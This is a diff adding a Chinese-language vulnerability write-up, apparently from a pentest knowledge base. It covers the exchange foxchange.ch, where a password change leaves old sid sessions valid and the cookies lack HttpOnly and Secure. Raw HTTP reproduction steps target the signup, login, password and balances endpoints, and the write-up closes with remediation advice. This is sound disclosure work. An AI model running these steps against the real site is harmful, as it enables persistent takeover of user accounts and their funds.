@@ -1,0 +1,144 @@
+# foxchange.ch 改密不吊销既有 sid 会话（持久账户接管）
+
+## 1. 指纹与端点
+
+- 站型：自研加密交易所，前端 Vue3 SPA，认证走 JSON REST `/api/*`，统一信封 `{"code":0,"result":...,"rid":"...","success":true}`。
+- 会话：服务端 opaque `sid` Cookie（UUID 形态），有效期固定 7 天。
+- 相关端点：
+
+| 方法 | 路径 | 作用 |
+|---|---|---|
+| POST | `/api/signUp` | 注册即签发 sid（无需邮箱验证） |
+| POST | `/api/auth/signIn` | 登录再签发一个 sid |
+| POST | `/api/user/password` | 改密（需 oldPassword） |
+| GET | `/api/user/current` | 当前会话身份（判定会话是否有效） |
+| GET | `/api/balances` | 资金类接口（判定影响面） |
+
+- 管理端 `/adminka` 与业务端共用同一个 sid：其 bundle 内登录态判断也走 `/api/user/current`，退出逻辑即清除同一 sid Cookie —— 故会话劫持面同时覆盖管理端。
+
+## 2. 前置
+
+1. 一个自注册账号（注册不需要邮箱验证，任意 `@invalid.test` 即可）。
+2. 至少一个该账号的有效 sid Cookie（signUp 或 signIn 取得）。
+3. `curl --noproxy '*'` 直连源站。**这是硬性前提**：经平台 mitmproxy 访问该站恒返 502，会得出全阴性假结论。
+
+## 3. 复现（原始请求）
+
+### 步骤 1 — 注册即拿会话，同时看 Cookie 安全属性
+
+```http
+POST /api/signUp HTTP/1.1
+Host: i.<主域>
+Content-Type: application/json
+
+{"email":"probe-<RAND>@invalid.test","password":"<PWD_OLD>"}
+```
+
+```http
+HTTP/1.1 200 OK
+Set-Cookie: sid=<SID1>; expires=Thu, 19 Nov 2026 14:35:33 GMT; path=/; SameSite=Lax
+{"code":0,"result":{"id":"<UUID>","email":"probe-<RAND>@invalid.test","emailVerified":false},"success":true}
+```
+
+判据其一：`Set-Cookie` **既无 `HttpOnly` 也无 `Secure`**（安全基线应为 `HttpOnly; Secure`），且 `expires` 跨 7 天。
+
+### 步骤 2 — 再登录，产生第二个并行会话
+
+```http
+POST /api/auth/signIn HTTP/1.1
+Host: i.<主域>
+Content-Type: application/json
+
+{"email":"probe-<RAND>@invalid.test","password":"<PWD_OLD>"}
+```
+
+```http
+HTTP/1.1 200 OK
+Set-Cookie: sid=<SID2>; path=/; SameSite=Lax
+{"code":0,"result":null,"success":true}
+```
+
+说明服务端无单会话约束：重新登录既不会挤掉旧会话，也无法作为「踢出验证者会话」的应急手段。
+
+### 步骤 3 — 用 sid#2 改密
+
+```http
+POST /api/user/password HTTP/1.1
+Host: i.<主域>
+Cookie: sid=<SID2>
+Content-Type: application/json
+
+{"oldPassword":"<PWD_OLD>","newPassword":"<PWD_NEW>"}
+```
+
+```json
+{"code":0,"result":null,"rid":"00-7b4fec843e7f24e36f49294a34607bfb-ef0a26...-01","success":true}
+```
+
+### 步骤 4 — 阴性对照：确认改密真的落库（不可跳过）
+
+```http
+POST /api/auth/signIn  {"email":"probe-<RAND>@invalid.test","password":"<PWD_OLD>"}
+→ {"code":500,"message":null,"success":false}
+
+POST /api/auth/signIn  {"email":"probe-<RAND>@invalid.test","password":"<PWD_NEW>"}
+→ {"code":0,"result":null,"success":true}
+```
+
+没有这一步，就无法区分「改密生效但会话没吊销」和「改密压根没成功」。
+
+### 步骤 5 — 核心证据：改密前签发的旧会话仍有效
+
+```http
+GET /api/user/current HTTP/1.1
+Host: i.<主域>
+Cookie: sid=<SID1>          ← signUp 时签发、比改密更早
+```
+
+```json
+{"code":0,"result":{"country":"IE","email":"probe-<RAND>@invalid.test","emailVerified":false,"id":"<UUID>"},"success":true}
+```
+
+`sid=<SID2>`（执行改密的那个会话）同样返回 200。
+
+```http
+GET /api/balances HTTP/1.1
+Host: i.<主域>
+Cookie: sid=<SID1>
+```
+
+```json
+{"code":0,"result":[{"amount":"0","coin":"USDC"},{"amount":"0","coin":"BCH"},{"amount":"0","coin":"SOL"},{"amount":"0","coin":"USDT"}, ... 共 18 项],"success":true}
+```
+
+说明接管面不止于读取个人资料，可直接触达余额/提现/划转等资金类接口。
+
+## 4. 判定标准
+
+三条同时成立才判 high：
+
+1. **旧口令失效**（改密确实落库）；
+2. **改密前签发的 sid 仍可访问 `/api/user/current`**（会话未吊销）；
+3. **`Set-Cookie` 缺 `HttpOnly` 且缺 `Secure`**，`expires` ≈ +7 天。
+
+只有第 2 条、缺第 3 条时降级为「会话吊销缺失」（medium）。
+
+## 5. 证伪条件
+
+- 改密后任一旧 sid 访问 `/api/user/current` 返回 401/403；
+- 或 `Set-Cookie` 中出现 `HttpOnly` / `Secure`。
+
+任一成立则本结论不适用。
+
+## 6. 常见失败原因（按出现频率）
+
+1. **走了代理**：未加 `--noproxy '*'` → 502 或空回，全阴性。这是本题最大的假阴性来源。
+2. **只用新会话验证**：拿改密后重新登录签发的 sid 去测，必然 200，属假阳性。
+3. **注册用了已存在邮箱**：`/api/signUp` 的 `result` 会变 `null`（二态 = 账号存在性 oracle，属另一条结论 kb#28453），此时拿不到新会话。
+4. **只测 `/api/user/current` 不测 `/api/balances`**：会把影响面判轻。
+
+## 7. 处置建议（给防守方）
+
+- 改密 / 重置口令 / 登出全部设备时，服务端按 `user_id` 吊销该用户全部 sid（或版本号递增）。
+- `sid` Cookie 补 `HttpOnly; Secure; SameSite=Strict`，并缩短绝对有效期、加空闲超时。
+- 关键操作（改密、提现、划转、修改收款地址）加二次认证（现有口令 + TOTP/邮件码）。
